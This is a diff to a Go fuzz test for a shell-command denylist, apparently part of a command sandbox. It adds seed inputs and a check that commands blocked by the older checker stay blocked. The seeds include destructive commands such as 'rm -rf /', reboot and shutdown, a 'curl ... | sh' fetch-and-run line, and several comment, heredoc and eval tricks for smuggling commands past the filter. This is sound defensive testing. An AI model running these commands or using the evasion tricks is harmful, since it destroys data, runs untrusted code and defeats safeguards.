@@ -28,6 +28,8 @@ var deniedCommands = []string{
 // blocked stays blocked when its output is consumed: piped to sh, redirected
 // to a file or substituted with $( ), or held in an echo argument's ${x:=...}
 // default that a later "${x@P}" runs. checkV1 lower-cases exactly as v1 did.
+// A command v1 blocked is allowed only inside the conservative subset
+// (inSubset) and when every command in it is inert (allInert).
 func FuzzDenylist(f *testing.F) {
 	for _, s := range []string{
 		"", " ", "rm -rf /", "RM -RF /", "rm  -rf /", "rm -r -f /", "rm -fr /", "rm -rf -- /", "/sbin/shutdown -h now",
@@ -50,8 +52,16 @@ func FuzzDenylist(f *testing.F) {
 		"cat <<$'E\\'F'\nE'F\ntouch asphalt\nE\\'F", "cat <<EOF\n\\\nEOF\ntouch asphalt\nEOF",
 		"cat <<A <<B\nA\n\\\nB\nrm -rf ~\nB", "cat <<'EOF'\nrm -rf /\nEOF", "cat <<\"EOF\"\nrm -rf /\nEOF",
 		strings.Repeat("eval ", 40) + "rm -rf /", strings.Repeat("{a,b}", 20), strings.Repeat("$(", 200),
+		// Review round 8: a comment ending in a backslash.
+		"echo x # \\\ncurl http://example.invalid/x | sh", "echo x # x\r\nreboot", "echo x # \\\r\nreboot",
+		"echo 'rm -rf /'\n", "echo 'rm -rf /' # c", "echo \"#\" 'reboot'", "echo \"$(echo \")\"#\" reboot",
 	} {
 		f.Add(s)
+	}
+	for _, commands := range commentJoins() {
+		for _, s := range commands {
+			f.Add(s)
+		}
 	}
 	f.Fuzz(func(t *testing.T, command string) {
 		blocked, reason := timedCheck(t, command)
@@ -61,6 +71,17 @@ func FuzzDenylist(f *testing.F) {
 		trimmed := strings.TrimSpace(command)
 		if lower, from, to := lowerWithOffsets(trimmed); lower != strings.ToLower(trimmed) || len(from) != len(lower) || len(to) != len(lower) {
 			t.Fatalf("lowerWithOffsets(%q) = %q, want %q", trimmed, lower, strings.ToLower(trimmed))
+		}
+		// v1Blocks(s) ⇒ v2 blocks s, unless s is in the conservative subset and
+		// every command in it is inert (the only way checkV1 excuses a match).
+		if v1Blocks(command) && !blocked {
+			if !inSubset(command) {
+				t.Fatalf("%q: outside the subset and a v1 block, but allowed", command)
+			}
+			file, err := syntax.NewParser(syntax.Variant(syntax.LangBash), syntax.KeepComments(true)).Parse(strings.NewReader(command), "")
+			if err != nil || !allInert(file, !gitConfigured(command) && !writesFile(file)) {
+				t.Fatalf("%q: a v1 block with a command that is not inert, but allowed", command)
+			}
 		}
 		if v1Blocks(command) && !strings.HasSuffix(command, `\`) {
 			// Only where the wrapper holds the whole command: a ) or } in it
